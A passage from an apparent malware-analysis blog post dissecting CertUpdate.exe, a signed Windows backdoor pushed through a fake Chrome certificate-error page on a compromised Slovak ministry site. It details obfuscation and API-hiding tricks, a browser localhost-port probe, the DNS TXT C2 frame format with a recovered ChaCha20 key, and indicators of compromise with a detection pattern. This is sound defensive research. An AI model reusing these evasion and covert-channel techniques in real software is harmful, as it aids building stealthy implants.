+  <figcaption>Figure 5: Key lines of the stage-2 script.</figcaption>
+</figure>
+
+<ol>
+<li>It logs every visit: <code>platform_send_data()</code> POSTs to the same Worker URL on page load, so the operator sees the IP and Referer of every visitor, Windows or not.</li>
+<li>It checks whether the visitor is already infected: <code>isLocalPortOpen(62800)</code> opens a WebSocket to <code>ws://127.0.0.1:62800</code> and a second one to a port assumed closed (<code>61431</code>). If the first connects, or both fail with timings more than 250 ms apart, the port is treated as open. This works even though the implant does not speak WebSocket.</li>
+<li>It only targets Windows: the trigger runs only when <code>navigator.userAgent</code> contains <code>Windows NT</code> and port 62800 is closed. It then calls <code>www()</code>, which replaces the whole page with the lure.</li>
+<li>It carries an unused targeting filter: <code>isAllowedSourceIp()</code> checks the visitor's public IP (from <code>api.ipify.org</code>) against the prefixes <code>212.14.</code> and <code>194.87.</code>, but nothing calls it. It looks prepared for narrowing delivery to specific networks.</li>
+</ol>
+<h2 id="the-lure">The Lure<a class="headerlink" href="#the-lure" title="Permanent link">&para;</a></h2>
+<p><code>www()</code> swaps the page for a clone of a Chrome error page with the error code <code>ERR_SSL_VERSION_OR_CIPHER_DISMATCH</code> (the misspelling is the operator's) and a button labelled "Click Download Certificate", followed by "After the download is complete, open (or double-click) the certificate file." Figure 6 is that template rebuilt offline, with scripts and handlers stripped and a Content-Security-Policy that blocks every request.</p>
+<figure>
+  <img src="../images/CertUpdate-Figure-05.png" alt="The fake Chrome error page as a Windows visitor saw it">
+  <figcaption>Figure 6: The fake Chrome error page as a Windows visitor saw it.</figcaption>
+</figure>
+
+<h2 id="certupdateexe-at-a-glance">CertUpdate.exe at a Glance<a class="headerlink" href="#certupdateexe-at-a-glance" title="Permanent link">&para;</a></h2>
+<p>The payload is a 64-bit Windows GUI executable that dresses up as a Windows component (Figure 7). The version resource names the company "WatMC" (the same name as the C2 domain), the description "Certificate Update Component" and the version <code>10.0.22621.1</code>, which is a real Windows 11 build number. The compile timestamp is zeroed, and the Rich header and debug directory have been removed. The only import is KERNEL32, and everything it needs from that DLL is standard C runtime material.</p>
+<figure>
+  <img src="../images/CertUpdate-Figure-06.png" alt="PE triage of CertUpdate.exe">
+  <figcaption>Figure 7: PE triage of <code>CertUpdate.exe</code>.</figcaption>
+</figure>
+
+<table>
+<thead>
+<tr>
+<th>Property</th>
+<th>Value</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>SHA-256</td>
+<td><code>b5e3f78bcfe29ca6463a25d47373cb03a0659a6672542011d1cf7407f51ef7ed</code></td>
+</tr>
+<tr>
+<td>SHA-1</td>
+<td><code>f87b1c3af2a491d84fadbc3e2958c9ba38eb4654</code></td>
+</tr>
+<tr>
+<td>MD5</td>
+<td><code>3cf88fc2daac6d675fa6574099def952</code></td>
+</tr>
+<tr>
+<td>Size</td>
+<td>859,296 bytes</td>
+</tr>
+<tr>
+<td>Type</td>
+<td>PE32+ GUI, x86-64, MSVC linker 14, static CRT</td>
+</tr>
+<tr>
+<td>imphash</td>
+<td><code>04320ab1fd246ea829b97433ea9f9298</code></td>
+</tr>
+<tr>
+<td>Compile time</td>
+<td><code>0</code> (zeroed)</td>
+</tr>
+</tbody>
+</table>
+<p>It is also signed. The leaf certificate was issued by Certum to an individual, "Jin Hong", in Chongqing, China, and it was valid from 12 January 2026 (Figure 8). VirusTotal tags the file as carrying a revoked certificate.</p>
+<figure>
+  <img src="../images/Pasted image 20261207153439.png" alt="The Authenticode leaf certificate">
+  <figcaption>Figure 8: The Authenticode leaf certificate.</figcaption>
+</figure>
+
+<h2 id="what-is-not-in-the-file">What Is Not in the File<a class="headerlink" href="#what-is-not-in-the-file" title="Permanent link">&para;</a></h2>
+<p>The first thing that stood out was what was missing. The C2 domain, the DNS and socket DLL names, the ChaCha20 key, the mutex name and a 25-character secret I later found in memory are all absent from the binary, in ASCII and in UTF-16 (Figure 9). The only crypto artefact in the clear is the RFC 4648 base32 alphabet at the very start of <code>.rdata</code>, which hints at what is coming.</p>
+<figure>
+  <img src="../images/CertUpdate-Figure-08.png" alt="Strings that exist only at runtime">
+  <figcaption>Figure 9: Strings that exist only at runtime.</figcaption>
+</figure>
+
+<p>The automated tools agree that there is little to grab. FLOSS emulates for about 400 seconds and recovers nothing meaningful. capa finds a handful of capabilities (ChaCha or Salsa20, murmur3, SHA-256, XOR, PEB access, runtime linking, export parsing, file read, write and delete). No YARA family rule matches, and the "AutoIt compiled, UPX packed" labels from an automated REMnux pass are false positives, since both unpackers fail and Detect It Easy finds no packer.</p>
+<h2 id="obfuscation">Obfuscation<a class="headerlink" href="#obfuscation" title="Permanent link">&para;</a></h2>
+<h3 id="a-plain-chacha20-core">A Plain ChaCha20 Core<a class="headerlink" href="#a-plain-chacha20-core" title="Permanent link">&para;</a></h3>
+<p>The cipher is ChaCha20, and its block function at <code>0x140002900</code> is easy to spot because the "expand 32-byte k" constants<sup id="fnref:1"><a class="footnote-ref" href="#fn:1">1</a></sup> are loaded as register immediates (Figure 10).</p>
+<figure>
+  <img src="../images/Pasted image 20261207154405.png" alt="The ChaCha20 block function in radare2">
+  <figcaption>Figure 10: The ChaCha20 block function in radare2.</figcaption>
+</figure>
+
+<h3 id="control-flow-flattening-with-encoded-jump-tables">Control-Flow Flattening with Encoded Jump Tables<a class="headerlink" href="#control-flow-flattening-with-encoded-jump-tables" title="Permanent link">&para;</a></h3>
+<p>Almost all of the implant's own logic is flattened. In plain terms, the malware hides its own control flow, so analysis tools can't tell which piece of code runs after which. Instead of branching directly, each block computes a state value from 64-bit constants and lookup tables (XOR, SUB, IMUL), uses it to index a jump table, adds a per-dispatcher 64-bit key to the entry and jumps to the result with <code>jmp rax</code>. Ghidra counts 112 of these register jumps in <code>.text</code>. The tables never hold usable code pointers. Figure 11 shows the dispatcher that leads to the <code>LoadLibraryA</code> calls: it reads <code>[0x1400c24e0 + idx*8]</code>, adds <code>0x56549f86fdda8a52</code> and jumps. Adding that key to the stored entries turns every one of them into a valid <code>.text</code> address.</p>
+<figure>
+  <img src="../images/Pasted image 20261207160520.png" alt="A flattened dispatcher and its encoded jump table, decoded">
+  <figcaption>Figure 11: A flattened dispatcher and its encoded jump table, decoded.</figcaption>
+</figure>
+
+<h3 id="hash-based-api-resolution">Hash-Based API Resolution<a class="headerlink" href="#hash-based-api-resolution" title="Permanent link">&para;</a></h3>
+<p>The import table lists only C runtime functions from KERNEL32. Everything the implant actually uses (sockets, DNS, process creation and so on) is resolved at runtime. A static initialiser loads <code>iphlpapi.dll</code>, <code>shell32.dll</code>, <code>advapi32.dll</code> and <code>dnsapi.dll</code>, then walks the PEB loader list and each module's export table, hashing names (capa flags murmur3) until it finds what it needs, and stores the pointers in a table in <code>.data</code> (Figure 12). If any lookup fails, <code>WinMain</code> returns 2 and the process exits quietly. That design matters for anyone trying to emulate it, as the next section shows.</p>
+<figure>
+  <img src="../images/Pasted image 20261207161316.png" alt="KERNEL32.dll as the only imported DLL and the four LoadLibraryA calls">
+  <figcaption>Figure 12: <code>KERNEL32.dll</code>, the only imported DLL, and the four <code>kernel32.LoadLibraryA</code> calls from <code>0x140036ffa</code> for <code>iphlpapi.dll</code>, <code>shell32.dll</code>, <code>advapi32.dll</code> and <code>dnsapi.dll</code>.</figcaption>
+</figure>
+
+<h2 id="getting-it-to-run">Getting It to Run<a class="headerlink" href="#getting-it-to-run" title="Permanent link">&para;</a></h2>
+<p>With the strings and the control flow both hidden, static analysis was going to take days. Emulating the whole sample with Speakeasy was quicker, but stock Speakeasy does not get past the C runtime start-up (Figure 13). These are the obstacles in the order I hit them, and what fixed each one.</p>
+<figure>
+  <img src="../images/Pasted image 20261207161828.png" alt="A Speakeasy obstacle in a default emulation">
+  <figcaption>Figure 13: A Speakeasy obstacle in a default emulation.</figcaption>
+</figure>
+
+<table>
+<thead>
+<tr>
+<th>#</th>
+<th>What happened</th>
+<th>Why</th>
+<th>Fix</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>1</td>
+<td><code>unsupported_api kernel32.FlsGetValue2</code> after 36 API calls</td>
+<td>The MSVC CRT asks for <code>FlsGetValue2</code>, which Speakeasy does not implement</td>
+<td>Store values in a <code>FlsSetValue</code> hook and return them from a <code>FlsGetValue2</code> stub</td>
+</tr>
+<tr>
+<td>2</td>
+<td><code>unsupported_api InitOnceBeginInitialize</code></td>
+<td>C++ thread-safe statics</td>
+<td>Stubs for <code>InitOnce*</code>, SRW locks, condition variables, <code>GetTickCount64</code></td>
+</tr>
+<tr>
+<td>3</td>
+<td><code>WinMain</code> returns 2, <code>ExitProcess(2)</code> after about 90 s</td>
+<td>Memory-read hooks show <code>WinMain</code> walking kernel32 (155,750 reads), shell32 and iphlpapi exports, then giving up. Speakeasy's stand-in DLLs only export the APIs Speakeasy itself implements, so the hash resolver never finds its targets</td>
+<td>Populate every stand-in DLL with the full export list of Wine's real x86_64 PE DLLs, each name backed by a logging stub</td>
+</tr>
+<tr>
+<td>4</td>
+<td>kernel32 still had only 816 exports</td>
+<td><code>Kernel32.__init__</code> wipes <code>self.funcs</code> after the base constructor and rebuilds it with <code>__get_hook_attrs__</code></td>
+<td>Patch <code>__get_hook_attrs__</code> as well</td>
+</tr>
+<tr>
+<td>5</td>
+<td>Crashes in <code>LoadLibraryExW</code> and <code>GetStartupInfoW</code></td>
+<td>Speakeasy implements <code>LoadLibraryEx</code> once and serves the A and W variants by stripping the suffix, so my exact-name stubs shadowed real handlers</td>
+<td>Skip a name when its A/W-stripped form is already implemented</td>
+</tr>
+<tr>
+<td>6</td>
+<td>Run reaches the resolver but times out</td>
+<td>My own per-read Python hooks were the bottleneck (millions of callbacks)</td>
+<td>Remove them. Resolution then takes about 20 minutes</td>
+</tr>
+<tr>
+<td>7</td>
+<td>One ChaCha20 call, one <code>DnsQueryEx</code>, then an endless 100 ms wait</td>
+<td>Asynchronous <code>DnsQueryEx</code> waits for a completion callback that a generic stub never fires</td>
+<td>Implement <code>DnsQueryEx</code>: parse <code>DNS_QUERY_REQUEST</code>, log the query, answer NXDOMAIN synchronously</td>
+</tr>
+</tbody>
+</table>
+<h2 id="start-up-behaviour">Start-Up Behaviour<a class="headerlink" href="#start-up-behaviour" title="Permanent link">&para;</a></h2>
+<p>Once the resolver is satisfied, the implant's start-up is short and deliberate (Figure 14).</p>
+<figure>
+  <img src="../images/Pasted image 20261207164055.png" alt="Main-thread start-up under emulation">
+  <figcaption>Figure 14: Main-thread start-up under emulation.</figcaption>
+</figure>
+
+<ol>
+<li>It loads the four DLLs and resolves 71 APIs.</li>
+<li>It creates the mutex <code>Global\{7C5D2E9A-4B31-4E6F-9C2A-8D7E1F3B5A09}</code> and checks <code>GetLastError</code> to see whether another copy is running.</li>
+<li>It opens a non-blocking TCP socket, binds it to <code>127.0.0.1:62800</code> and listens.</li>
+<li>It starts four worker threads.</li>
+<li>It asks <code>RtlGenRandom</code> (<code>SystemFunction036</code>) for 4 random bytes (the client ID) and then 12 bytes at a time (nonces and the session secret).</li>
+<li>It encrypts its first message with ChaCha20 and sends it as an asynchronous <code>DnsQueryEx</code> TXT query.</li>
+</ol>
+<p>The listener is the other half of the browser check in the stage-2 script. A worker thread accepts every connection on port 62800, immediately writes a fixed 57-byte HTTP response, reads up to 1 KB and closes the socket (Figure 15). When the lure page probes the port from an infected machine, something answers, and the visitor is not offered the download a second time.</p>
+<figure>
+  <img src="../images/CertUpdate-Figure-14.png" alt="The ChaCha20 call, the first DNS query and the loopback listener's reply">
+  <figcaption>Figure 15: The ChaCha20 call, the first DNS query and the loopback listener's reply.</figcaption>
+</figure>
+
+<h2 id="the-dns-protocol">The DNS Protocol<a class="headerlink" href="#the-dns-protocol" title="Permanent link">&para;</a></h2>
+<h3 id="query-layout">Query Layout<a class="headerlink" href="#query-layout" title="Permanent link">&para;</a></h3>
+<p>Every message is a single DNS TXT query with <code>DNS_QUERY_BYPASS_CACHE</code> set, so each one reaches the operator's name server rather than a resolver cache. The query name has a fixed 21-character header label, then the payload split into base32 labels of at most 63 characters, then the zone (Figure 16):</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-1-1"><a id="__codelineno-1-1" name="__codelineno-1-1" href="#__codelineno-1-1"></a>&lt;header&gt;.&lt;data label 1&gt;[.&lt;data label n&gt;].m.watmc.com
+</span><span id="__span-1-2"><a id="__codelineno-1-2" name="__codelineno-1-2" href="#__codelineno-1-2"></a>header = base32( type[1] | client_id[4] | sequence[4, big-endian] | 00000001 )
+</span><span id="__span-1-3"><a id="__codelineno-1-3" name="__codelineno-1-3" href="#__codelineno-1-3"></a>data   = each label is base32 (RFC 4648, no padding) of its own chunk, at most 39 bytes
+</span></code></pre></div>
+<table>
+<thead>
+<tr>
+<th>Type</th>
+<th>Meaning</th>
+<th>Body</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>0x21</code></td>
+<td>First contact, sequence 0</td>
+<td>Always 42 bytes</td>
+</tr>
+<tr>
+<td><code>0x23</code></td>
+<td>Data after the server has replied, sequence 1 and up</td>
+<td>Variable, encrypted under a session key</td>
+</tr>
+<tr>
+<td><code>0x25</code></td>
+<td>Poll for tasking</td>
+<td>None</td>
+</tr>
+</tbody>
+</table>
+<p>One detail is easy to get wrong. The last label before <code>.m.watmc.com</code> is often five characters long (<code>cbdss</code>, <code>V4OJK</code>), which looks like a random cache buster. It is not. It is the tail of the payload: follow-up messages end in labels of 5, 18 and 2 characters, and every first-contact body only comes to exactly 42 bytes if that label is included.</p>
+<figure>
+  <img src="../images/Pasted image 20261207164752.png" alt="Emulated query output">
+  <figcaption>Figure 16: Emulated query output.</figcaption>
+</figure>
+
+<h3 id="the-first-contact-message">The First-Contact Message<a class="headerlink" href="#the-first-contact-message" title="Permanent link">&para;</a></h3>
+<p>In emulation, the implant called the ChaCha20 core once, with the key <code>3c85ab2804d24e79fc1dd19e09293a84a872586e5d0e98fca6943d430cbcb190</code>, a 12-byte nonce and a block counter of 1, immediately before the first DNS query. The nonce was <code>000102030405060708090a0b</code>, which is simply Speakeasy's random-number generator producing sequential bytes. The same 12 bytes also appear at the front of the query's payload, which showed me the frame layout:</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-2-1"><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a>first-contact body (42 bytes) =
+</span><span id="__span-2-2"><a id="__codelineno-2-2" name="__codelineno-2-2" href="#__codelineno-2-2"></a>    nonce[12] | ChaCha20(key, counter=1, nonce, 00 02 | session_secret[12]) [14] | trailer[16]
+</span></code></pre></div>
+<p>The key is static in this build. It decrypts the first-contact messages captured by VirusTotal's and Intezer's sandboxes on 2 December as well as my emulated one, and every plaintext starts with <code>00 02</code> followed by 12 random bytes (Figure 17).</p>
+<p>The 16-byte trailer is an authenticator of some kind. I could not identify its construction: it is not RFC 8439 ChaCha20-Poly1305 (with or without the header as associated data), and no HMAC-SHA256, SHA1, MD5 or SHA512 over the obvious inputs reproduces it.</p>
+<figure>
+  <img src="../images/CertUpdate-Figure-15.png" alt="Decoding captured beacons with the recovered key">
+  <figcaption>Figure 17: Decoding captured beacons with the recovered key.</figcaption>
+</figure>
+
+<h3 id="everything-after-the-handshake">Everything After the Handshake<a class="headerlink" href="#everything-after-the-handshake" title="Permanent link">&para;</a></h3>
+<p>The <code>0x23</code> messages do not decrypt with the static key, so everything after the first exchange uses a per-session key that depends on the server's reply. That is where any host information would travel, and I could not read it. What the <code>0x23</code> frames do prove is that the C2 was alive: the implant only sends them after the server has answered its first-contact message, and the public sandboxes captured them on 2 December 2026.</p>
+<p>During emulation, a 25-character string, <code>mR7pQ2kT9vX4wZ8nY5cL1dF6h</code>, also appeared on the heap (Figure 18). It is not in the file, so it is decrypted at runtime. It might be a pre-shared secret used in the session handshake, but none of the obvious derivations (SHA-256, SHA3, BLAKE2s, HMAC or PBKDF2 of it) produce the ChaCha20 key, so I am leaving its purpose open.</p>
+<figure>
+  <img src="../images/Pasted image 20261207165351.png" alt="The runtime-only 25-character string on the heap">
+  <figcaption>Figure 18: The runtime-only string <code>mR7pQ2kT9vX4wZ8nY5cL1dF6h</code> on the heap.</figcaption>
+</figure>
+
+<h2 id="what-the-operator-can-do">What the Operator Can Do<a class="headerlink" href="#what-the-operator-can-do" title="Permanent link">&para;</a></h2>
+<p>Because the implant resolves exactly the APIs it uses, the pointer table in <code>.data</code> is a reliable map of its capabilities. After the emulation, I scanned memory for values pointing into the stand-in DLLs and resolved each one back to a name. That recovered 71 entries between <code>.data+0x9110</code> and <code>.data+0x9cc8</code> (Figure 19).</p>
+<figure>
+  <img src="../images/CertUpdate-Figure-16.png" alt="The implant's hidden import table">
+  <figcaption>Figure 19: The implant's hidden import table.</figcaption>
+</figure>
+
+<table>
+<thead>
+<tr>
+<th>Capability</th>
+<th>APIs it resolves</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Run commands and programs</td>
+<td><code>CreateProcessA/W</code>, <code>WaitForSingleObject</code>, <code>GetExitCodeProcess</code>, <code>TerminateProcess</code>, <code>CommandLineToArgvW</code></td>
+</tr>
+<tr>
+<td>Contain child processes</td>
+<td><code>CreateJobObjectA</code>, <code>SetInformationJobObject</code>, <code>AssignProcessToJobObject</code></td>
+</tr>
+<tr>
+<td>Capture console output</td>
+<td><code>AttachConsole</code>, <code>GetStdHandle</code>, <code>SetConsoleCP</code>, <code>SetConsoleOutputCP</code>, <code>GetOEMCP</code>, <code>MultiByteToWideChar</code></td>
+</tr>
+<tr>
+<td>Browse and change the file system</td>
+<td><code>GetLogicalDrives</code>, <code>FindFirstFileW</code>, <code>FindNextFileW</code>, <code>CreateFileW</code>, <code>CreateDirectoryW</code>, <code>RemoveDirectoryW</code>, <code>DeleteFileW</code>, <code>NtCreateFile</code>, <code>NtWriteFile</code></td>
+</tr>
+<tr>
+<td>Load code into itself</td>
+<td><code>VirtualAlloc</code>, <code>NtAllocateVirtualMemory</code>, <code>NtProtectVirtualMemory</code>, <code>NtFlushInstructionCache</code>, <code>RtlAddFunctionTable</code>, <code>LoadLibraryA</code></td>
+</tr>
+<tr>
+<td>Fingerprint the host</td>
+<td><code>GetComputerNameExW</code>, <code>GetUserNameW</code>, <code>OpenProcessToken</code> + <code>GetTokenInformation</code>, <code>RtlGetVersion</code>, <code>GetAdaptersInfo</code>, <code>NtQuerySystemInformation</code></td>
+</tr>
+<tr>
+<td>C2 transport</td>
+<td><code>DnsQueryEx</code>, <code>DnsCancelQuery</code>, <code>DnsQuery_A</code>, <code>DnsFree</code>, <code>CreateEventW</code>, <code>SetEvent</code></td>
+</tr>
+<tr>
+<td>Infection marker</td>
+<td><code>WSAStartup</code>, <code>socket</code>, <code>ioctlsocket</code>, <code>bind</code>, <code>listen</code>, <code>select</code>, <code>accept</code>, <code>recv</code>, <code>send</code>, <code>closesocket</code></td>
+</tr>
+</tbody>
+</table>
+<p><code>RtlAddFunctionTable</code> next to the memory APIs is the signature of a manual x64 PE loader that registers exception unwind data, so the operator can push additional modules that run inside <code>CertUpdate.exe</code>.</p>
+<p>Just as telling is what is missing: no registry writes, services, scheduled tasks or Run keys, nothing for injecting into other processes, and no HTTP library. The implant has no built-in persistence that I could find, which leaves that decision to the operator.</p>
+<h3 id="what-i-did-not-find">What I Did Not Find<a class="headerlink" href="#what-i-did-not-find" title="Permanent link">&para;</a></h3>
+<p>I specifically looked for return-address spoofing through an ntdll gadget, since that is common in this kind of implant, and found no evidence of it (Figure 20). Every one of the 127,314 calls to a resolved API during emulation returned directly into the implant's own <code>.text</code>. Ghidra shows direct <code>CALL qword ptr [slot]</code> instructions into the API table, and nothing in the code searches for gadget byte patterns. One caveat: the command handlers never ran, because no server ever sent a command, so this covers the start-up, beacon and listener paths plus the static call sites.</p>
+<figure>
+  <img src="../images/CertUpdate-Figure-17.png" alt="Return addresses of resolved-API calls and Ghidra's view of the call sites">
+  <figcaption>Figure 20: Return addresses of resolved-API calls and Ghidra's view of the call sites.</figcaption>
+</figure>
+
+<h2 id="infrastructure">Infrastructure<a class="headerlink" href="#infrastructure" title="Permanent link">&para;</a></h2>
+<table>
+<thead>
+<tr>
+<th>Indicator</th>
+<th>What it is</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>m.watmc[.]com</code></td>
+<td>Delegated C2 zone. Public resolvers returned SERVFAIL on 7 December: the delegation exists, but the name server was not answering public recursion at that time</td>
+</tr>
+<tr>
+<td><code>ns1.watmc[.]com</code>, <code>mail.watmc[.]com</code></td>
+<td><code>38.147.187[.]12</code>, AS42960 (VH Global Limited). The same IP is embedded in the sample (per VirusTotal) and listed in the domain's SPF record</td>
+</tr>
+<tr>
+<td><code>update.watmc[.]com</code></td>
+<td><code>38.147.185[.]132</code>, same AS and /22</td>
+</tr>
+<tr>
+<td><code>watmc[.]com</code></td>
+<td>Registered 2018, moved to GoDaddy. Other subdomains look like phishing staging: <code>onedrive.</code>, <code>1drv.</code>, <code>sso.</code>, <code>pay.</code>, <code>scolarite.</code>, <code>api.</code></td>
+</tr>
+<tr>
+<td><code>onexss-api.super5hit.workers[.]dev</code></td>
+<td>The stage-2 lure and visit beacon</td>
+</tr>
+</tbody>
+</table>
+<p>The neighbourhood is busy. Other addresses in <code>38.147.184.0/22</code> carry indicators for Cobalt Strike C2 (<code>38.147.185[.]54</code>, <code>38.147.186[.]86</code>) and VShell stagers (<code>38.147.185[.]192</code>). That is context about the hosting, not evidence of who is behind this implant.</p>
+<h2 id="attribution">Attribution<a class="headerlink" href="#attribution" title="Permanent link">&para;</a></h2>
+<p>I assess with low to moderate confidence that the developer is Chinese-speaking. Each indicator is weak on its own:</p>
+<ul>
+<li>The tampered <code>custom.js</code> was re-saved through a Simplified Chinese (GBK) code page, which garbled the ministry's name (see "The Tampered Script").</li>
+<li>The lure's font stack includes "Microsoft Yahei", a Simplified Chinese UI font (see "The Lure").</li>
+<li>The code-signing certificate was issued to an individual in Chongqing (see "CertUpdate.exe at a Glance").</li>
+<li>The C2's /22 also hosts VShell stagers, a framework most often seen with Chinese-speaking operators (see "Infrastructure").</li>
+</ul>
+<p>I found no overlap with any known malware family or tracked adversary. Intezer finds 796 of the binary's 876 code genes unique. Its two-gene overlap with WezRat is too thin to mean anything, and the 27 genes shared with Node.js most likely come from a bundled open-source component.</p>
+<h2 id="disclosure">Disclosure<a class="headerlink" href="#disclosure" title="Permanent link">&para;</a></h2>
+<p>I downloaded the files and the directory listing at 08:55 UTC on 7 December 2026 and reported the compromise to SK-CERT the same day. By the afternoon, <code>predprod.mhsr[.]sk</code> was offline. Credit to SK-CERT for a very fast turnaround.</p>
+<h2 id="indicators-of-compromise">Indicators of Compromise<a class="headerlink" href="#indicators-of-compromise" title="Permanent link">&para;</a></h2>
+<table>
+<thead>
+<tr>
+<th>Indicator</th>
+<th>Type</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>b5e3f78bcfe29ca6463a25d47373cb03a0659a6672542011d1cf7407f51ef7ed</code></td>
+<td>SHA-256</td>
+<td><code>CertUpdate.exe</code> backdoor</td>
+</tr>
+<tr>
+<td><code>3cf88fc2daac6d675fa6574099def952</code></td>
+<td>MD5</td>
+<td><code>CertUpdate.exe</code></td>
+</tr>
+<tr>
+<td><code>f87b1c3af2a491d84fadbc3e2958c9ba38eb4654</code></td>
+<td>SHA-1</td>
+<td><code>CertUpdate.exe</code></td>
+</tr>
+<tr>
+<td><code>04320ab1fd246ea829b97433ea9f9298</code></td>
+<td>imphash</td>
+<td><code>CertUpdate.exe</code></td>
+</tr>
+<tr>
+<td><code>a3f743b32a42054ec658507601fc524a297c7f88b912d628616503c151a96c4c</code></td>
+<td>SHA-256</td>
+<td>Tampered <code>custom.js</code></td>
+</tr>
+<tr>
+<td><code>6d67df052f76b377bff15687899e730f</code></td>
+<td>Certificate serial</td>
+<td>Certum Code Signing 2021 CA, subject "Jin Hong", Chongqing</td>
+</tr>
+<tr>
+<td><code>hxxps://predprod.mhsr[.]sk/js/CertUpdate.exe</code></td>
+<td>URL</td>
+<td>Payload delivery</td>
+</tr>
+<tr>
+<td><code>hxxps://predprod.mhsr[.]sk/js/custom.js</code></td>
+<td>URL</td>
+<td>Tampered site script with the loader</td>
+</tr>
+<tr>
+<td><code>hxxps://onexss-api.super5hit.workers[.]dev/76c6</code></td>
+<td>URL</td>
+<td>Stage-2 lure script and visit beacon</td>
+</tr>
+<tr>
+<td><code>*.m.watmc[.]com</code></td>
+<td>Domain</td>
+<td>DNS C2 zone (TXT queries)</td>
+</tr>
+<tr>
+<td><code>watmc[.]com</code></td>
+<td>Domain</td>
+<td>C2 parent domain</td>
+</tr>
+<tr>
+<td><code>ns1.watmc[.]com</code>, <code>mail.watmc[.]com</code></td>
+<td>Domain</td>
+<td><code>38.147.187[.]12</code></td>
+</tr>
+<tr>
+<td><code>update.watmc[.]com</code></td>
+<td>Domain</td>
+<td><code>38.147.185[.]132</code></td>
+</tr>
+<tr>
+<td><code>38.147.187[.]12</code></td>
+<td>IPv4</td>
+<td>C2 name server, embedded in the sample</td>
+</tr>
+<tr>
+<td><code>38.147.185[.]132</code></td>
+<td>IPv4</td>
+<td><code>update.watmc.com</code></td>
+</tr>
+<tr>
+<td><code>^e[a-z2-7]{15}aaaac\.</code></td>
+<td>DNS pattern</td>
+<td>Generic C2 header label</td>
+</tr>
+<tr>
+<td><code>Global\{7C5D2E9A-4B31-4E6F-9C2A-8D7E1F3B5A09}</code></td>
+<td>Mutex</td>
+<td>Single-instance mutex</td>
+</tr>
+<tr>
+<td><code>127.0.0.1:62800/tcp</code></td>
+<td>Listener</td>
+<td>Infection marker, answers <code>HTTP/1.1 200 OK</code></td>
+</tr>
+<tr>
+<td><code>3c85ab2804d24e79fc1dd19e09293a84a872586e5d0e98fca6943d430cbcb190</code></td>
+<td>ChaCha20 key</td>
+<td>First-contact messages</td>
+</tr>
+<tr>
+<td><code>WatMC</code> / <code>Certificate Update Component</code></td>
+<td>Version info</td>
+<td>CompanyName / FileDescription</td>
+</tr>
+</tbody>
+</table>
+<div class="footnote">
+<hr />
+<ol>
+<li id="fn:1">
+<p>IETF RFC 8439, "ChaCha20 and Poly1305 for IETF Protocols." <a href="https://www.rfc-editor.org/rfc/rfc8439">https://www.rfc-editor.org/rfc/rfc8439</a>&#160;<a class="footnote-backref" href="#fnref:1" title="Jump back to footnote 1 in the text">&#8617;</a></p>
+</li>
+</ol>
+</div>
+
+
+
+
+
+
+
+  
+  
+
+
+
+
+  
+
+
+
+      
+    </article>
+  </div>
+
+          
+<script>var target=document.getElementById(location.hash.slice(1));target&&target.name&&(target.checked=target.name.startsWith("__tabbed_"))</script>
+        </div>
+        
+          <button type="button" class="md-top md-icon" data-md-component="top" hidden>
+  
+  <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="M13 20h-2V8l-5.5 5.5-1.42-1.42L12 4.16l7.92 7.92-1.42 1.42L13 8z"/></svg>
+  Back to top
+</button>
+        
+      </main>
+      
+<footer class="site-footer-custom">
+  <div class="site-footer-inner">
+    <span class="footer-note">v0lundr.github.io · TLP:WHITE</span>
+    <div class="footer-links">
+      <a href="https://github.com/V0lundr" target="_blank" rel="noopener">GitHub</a>
+      <a href="/feed_rss_created.xml" target="_blank" rel="noopener">RSS</a>
+    </div>
+  </div>
+</footer>
+
+<style>
+  /* Hide default Material footer */
+  .md-footer { display: none !important; }
+
+  .site-footer-custom {
+    border-top: 1px solid #1e2535;
+    background: #07090f;
+    padding: 1.5rem 0;
+  }
+
+  .site-footer-inner {
+    max-width: 1200px;
+    margin: 0 auto;
+    padding: 0 2rem;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    flex-wrap: wrap;
+    gap: 1rem;
+  }
+
+  .footer-note {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 0.65rem;
+    color: #5a6478;
+    letter-spacing: 0.06em;
+  }
+
+  .footer-links {
+    display: flex;
+    gap: 1.5rem;
+  }
+
+  .footer-links a {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 0.65rem;
+    letter-spacing: 0.08em;
+    text-transform: uppercase;
+    color: #5a6478;
+    text-decoration: none;
+    transition: color 0.15s;
+  }
+
+  .footer-links a:hover { color: #e8a84c; }
+</style>
+
+    </div>
+    <div class="md-dialog" data-md-component="dialog">
+      <div class="md-dialog__inner md-typeset"></div>
+    </div>
+    
+    
+    
+      
+      
+      <script id="__config" type="application/json">{"annotate": null, "base": "../..", "features": ["navigation.tabs", "navigation.top", "navigation.footer", "search.suggest", "search.highlight", "content.code.copy", "content.code.annotate", "content.tooltips"], "search": "../../assets/javascripts/workers/search.2c215733.min.js", "tags": null, "translations": {"clipboard.copied": "Copied to clipboard", "clipboard.copy": "Copy to clipboard", "search.result.more.one": "1 more on this page", "search.result.more.other": "# more on this page", "search.result.none": "No matching documents", "search.result.one": "1 matching document", "search.result.other": "# matching documents", "search.result.placeholder": "Type to start searching", "search.result.term.missing": "Missing", "select.version": "Select version"}, "version": null}</script>
+    
+    
+      <script src="../../assets/javascripts/bundle.79ae519e.min.js"></script>
+      
+        <script src="../../javascripts/fix.js"></script>
+      
+    
+  </body>
+</html>
